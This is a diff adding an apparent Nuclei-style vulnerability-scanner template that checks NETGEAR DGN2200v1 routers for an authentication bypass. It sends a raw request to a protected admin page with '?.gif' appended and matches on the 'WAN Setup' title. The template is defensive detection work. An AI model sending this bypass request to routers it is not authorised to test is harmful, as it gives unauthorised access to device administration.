@@ -1,0 +1,35 @@
+id: netgear-router-auth-bypass
+info:
+  name: NETGEAR DGN2200v1 - Authentication Bypass
+  severity: high
+  tags:
+  - netgear
+  - auth-bypass
+  - router
+  - vuln
+requests:
+- raw:
+  - 'GET /WAN_wan.htm?.gif HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: */*
+
+    '
+  - 'GET /WAN_wan.htm?.gif HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: */*
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <title>WAN Setup</title>
